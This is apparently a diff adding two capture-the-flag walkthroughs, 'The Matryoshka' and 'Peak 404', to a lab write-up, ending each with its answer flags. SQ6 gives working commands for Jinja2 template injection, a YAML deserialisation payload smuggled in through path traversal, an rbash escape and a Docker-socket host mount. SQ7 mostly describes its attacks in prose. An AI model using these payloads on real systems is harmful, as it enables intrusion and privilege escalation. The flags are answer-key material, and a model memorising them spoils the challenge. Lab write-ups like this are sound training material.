@@ -374,3 +374,187 @@ Flag:
 ```text
 THM{Th3_N1ght_H@s_G0n3_S1l3nt_Th1s_TiMe_Ar0unD}
 ```
+
+## SQ6: The Matryoshka
+
+I started with a full TCP scan. Most of the open ports were decoys, but the useful services were the Operator Portal on `5723`, anonymous FTP on `7319`, Redis on `2341`, and SSH on `4117`.
+
+The Operator Portal accepted the `node` parameter and evaluated it as a Jinja2 template. I confirmed SSTI with `{{7*7}}`, then used the template context to execute commands:
+
+```bash
+curl -G --data-urlencode \
+  "node={{ cycler.__init__.__globals__.os.popen('cat /app/flag.txt').read() }}" \
+  http://10.48.151.186:5723/status
+```
+
+The portal flag was:
+
+```text
+THM{the_portal_was_only_the_first_wall}
+```
+
+Reading `/etc/relay/pipeline.conf` showed that anonymous FTP feeds a collector, which writes normalized records for a builder. The builder watches `/ingest/normalized/manifests`.
+
+Next, I inspected the FTP service and found `sample-telemetry.log`. Its records used the format `timestamp|source|message`. The collector trusted the `source` field when constructing the output path, so I used `../manifests/` to place a YAML file in the builder's watched directory.
+
+My uploaded record was equivalent to:
+
+```text
+2026-12-17T04:26:00|../manifests/flag-name-source.yml|!!python/object/apply:os.system ["flag=$(cat /opt/build/flag.txt); echo 'message: hello' > \"/ingest/normalized/manifests/$flag.yml\""]
+```
+
+The builder used unsafe `yaml.load`, so the `!!python/object/apply:os.system` tag executed. The generated manifest was consumed and the FTP `processed` directory contained a build artifact named:
+
+```text
+THM{the_stream_compiles_what_you_feed_it}.yml.build
+```
+
+The builder environment also exposed the credentials for the next layer:
+
+```text
+RELAY_DEPLOY_HOST=gate
+RELAY_DEPLOY_USER=relay
+RELAY_DEPLOY_PASS=CypherStream2026!
+```
+
+I used those credentials to connect to SSH on port `4117`. The account opened an `rbash` restricted shell, but `vi` was allowed. I escaped it with:
+
+```text
+vi
+:set shell=/bin/bash
+:set shellcmdflag=-c
+:! /usr/local/bin/relay-token
+```
+
+This ran the root-owned SUID helper and returned:
+
+```text
+THM{a_shell_that_isnt_a_shell}
+```
+
+From the normal shell provided by `vi`, I accessed the internal deploy runner at `172.20.0.2:8000`. It accepted unauthenticated shell commands and mounted the host filesystem at `/host`:
+
+```bash
+/usr/bin/curl -s http://172.20.0.2:8000/deploy \
+  --data 'cat /host/root/host_root.flag'
+```
+
+This returned:
+
+```text
+THM{the_socket_was_the_skeleton_key}
+```
+
+The deploy sandbox could not directly read the protected vault because of its confinement, but it exposed the host Docker socket. I used the host Docker client through its glibc loader and mounted the host filesystem into a fresh Alpine container:
+
+```text
+/host/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 \
+  --library-path /host/lib/x86_64-linux-gnu \
+  /host/usr/bin/docker -H unix:///host/run/docker.sock \
+  run --rm -v /:/mnt alpine:3.20 \
+  cat /mnt/opt/relay/vault/flag.txt
+```
+
+The protected vault flag was:
+
+```text
+THM{root_in_a_box_is_not_root_on_the_mountain}
+```
+
+Finally, I checked the standalone Redis service. It required no authentication:
+
+```bash
+redis-cli -h 10.48.151.186 -p 2341 --raw KEYS '*'
+redis-cli -h 10.48.151.186 -p 2341 --raw GET cypher:side_flag
+```
+
+This returned the last flag:
+
+```text
+THM{nothing_in_this_town_is_where_it_should_be}
+```
+
+Flags:
+
+```text
+THM{the_portal_was_only_the_first_wall}
+THM{the_stream_compiles_what_you_feed_it}
+THM{a_shell_that_isnt_a_shell}
+THM{the_socket_was_the_skeleton_key}
+THM{root_in_a_box_is_not_root_on_the_mountain}
+THM{nothing_in_this_town_is_where_it_should_be}
+```
+
+
+## SQ7: Peak 404 — Summit Not Found
+
+I started with a TCP scan and then checked the stage-gated services manually. The useful endpoints were the Summit Station intranet on `8080`, the Permit Office on `8443`, RED services on `9100/9101`, the BLUE route planner on `9200`, SSH on `2201/2202`, and the two summit key locks on `9400/9401`.
+
+The intranet onboarding report disclosed the shared guest account `guest:summit-guest`. The handbook explained the important dependency: RED needs the BLUE station serial and enrollment secret, while BLUE needs the aiming key produced by RED. The Permit Office also made the path split explicit, so I used one session for each path and redeemed each permit at:
+
+```bash
+curl -G --data-urlencode 'token=THM{peak404_...}' \
+  http://10.48.188.233:8443/redeem
+```
+
+The RED base workflow had inconsistent Unicode canonicalisation. A full-width version of the expedition-lead identity passed a check that treated it differently during registration and authentication:
+
+```text
+ｅｘｐｅｄｉｔｉｏｎ.ｌｅａｄ
+```
+
+After reaching the RED quartermaster workflow, I redeemed the base permit:
+
+```text
+THM{peak404_base_red_9de94c726419}
+```
+
+The BLUE route planner authenticated requests with `MD5(secret || message)`. Since this is a secret-prefix construction, I used an MD5 length-extension attack to append valid route data without knowing the secret. That produced the BLUE base permit:
+
+```text
+THM{peak404_base_blue_c1d196d682ce}
+```
+
+For Camp Red, I followed the telemetry workflow on `9100` and its admin channel on `9101`. The route/telemetry input exposed a Boolean response oracle, so I used blind SQL injection to enumerate the station data needed by the enrollment step. The recovered data was combined with the aiming-key exchange from the BLUE path, and the resulting L2 permit was accepted by the Permit Office:
+
+```text
+THM{peak404_camp_red_6cdb09b25060}
+```
+
+Camp Blue used the `MST1` custom binary protocol. Its length handling truncated attacker-controlled values before validation, allowing a malformed packet to disclose stale heap data. The disclosure exposed the signing material used by the route planner; I used it with the signed file-reference workflow to obtain the BLUE L2 permit:
+
+```text
+THM{peak404_camp_blue_3485b9722120}
+```
+
+At High Camp Red, the signed configuration importer accepted include directives and performed privileged file operations without safely handling symbolic links. I used the symlink abuse to place my SSH public key in the `engineer-red` account’s `authorized_keys`, then connected to the RED high-camp service. The flag was:
+
+```text
+THM{peak404_red_rope_engineer_cb5df9b32072}
+```
+
+At High Camp Blue, the maintenance service authenticated a helper using only its PID over a Unix-domain socket. I won the PID-reuse race and combined it with the signing key recovered from the repository history to reach the `engineer-blue` environment:
+
+```text
+THM{peak404_blue_rope_engineer_e30359c97d46}
+```
+
+Finally, I coordinated the RED and BLUE engineer keys against the locks on `9400` and `9401`. The summit release code contained a use-after-free, which allowed the two-sided release condition to be satisfied and lit the Aurora Beacon.
+
+The final summit flag was:
+
+```text
+THM{peak404_twin_anchor_released_82f673c3aa20}
+```
+
+Flags:
+
+```text
+THM{peak404_base_red_9de94c726419}
+THM{peak404_base_blue_c1d196d682ce}
+THM{peak404_camp_red_6cdb09b25060}
+THM{peak404_camp_blue_3485b9722120}
+THM{peak404_red_rope_engineer_cb5df9b32072}
+THM{peak404_blue_rope_engineer_e30359c97d46}
+THM{peak404_twin_anchor_released_82f673c3aa20}
+```
